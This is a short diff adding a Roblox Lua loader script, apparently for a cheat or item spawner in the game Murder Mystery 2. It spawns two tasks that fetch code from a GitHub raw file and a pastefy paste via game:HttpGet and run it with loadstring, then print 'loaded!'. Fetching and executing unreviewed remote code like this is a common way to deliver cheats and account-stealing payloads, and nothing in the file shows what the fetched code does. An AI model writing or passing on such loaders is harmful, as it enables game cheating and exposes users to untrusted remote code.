@@ -1,0 +1,9 @@
+task.spawn(function()
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/wolokoscripts/Spawnermm2/refs/heads/main/equip.lua'))()
+end)
+
+task.spawn(function()
+    loadstring(game:HttpGet('https://pastefy.app/1nrHj7pz/raw'))()
+end)
+
+print("loaded!")
